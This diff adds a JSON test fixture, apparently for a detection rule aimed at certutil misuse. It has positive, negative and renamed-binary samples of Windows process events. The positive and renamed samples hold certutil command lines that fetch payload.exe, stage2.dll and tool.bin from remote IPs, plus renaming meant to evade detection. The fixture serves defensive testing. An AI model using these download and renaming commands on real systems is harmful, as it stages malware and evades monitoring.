@@ -1,0 +1,71 @@
+{
+  "positives": [
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-01.lab.internal"
+    },
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-01.lab.internal"
+    },
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-02.lab.internal"
+    }
+  ],
+  "negatives": [
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -hashfile \\ProgramData\\pkg\\installer.msi SHA256",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-01.lab.internal"
+    },
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -store my",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-01.lab.internal"
+    },
+    {
+      "Image": "\\SystemRoot\\System32\\certutil.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "certutil.exe -decode \\Temp\\cert.b64 \\Temp\\cert.der",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-02.lab.internal"
+    },
+    {
+      "Image": "\\SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "OriginalFileName": "PowerShell.EXE",
+      "CommandLine": "powershell.exe -Command Invoke-WebRequest http://192.0.2.15/pkg/app.msi -OutFile \\Temp\\app.msi",
+      "ParentImage": "\\SystemRoot\\System32\\services.exe",
+      "Hostname": "srv-files-02.lab.internal"
+    }
+  ],
+  "adversarial_renamed": [
+    {
+      "Image": "\\Users\\Public\\update-helper.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "update-helper.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-01.lab.internal"
+    },
+    {
+      "Image": "\\Users\\Public\\util-copy.exe",
+      "OriginalFileName": "CertUtil.exe",
+      "CommandLine": "util-copy.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+      "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+      "Hostname": "ws-02.lab.internal"
+    }
+  ]
+}
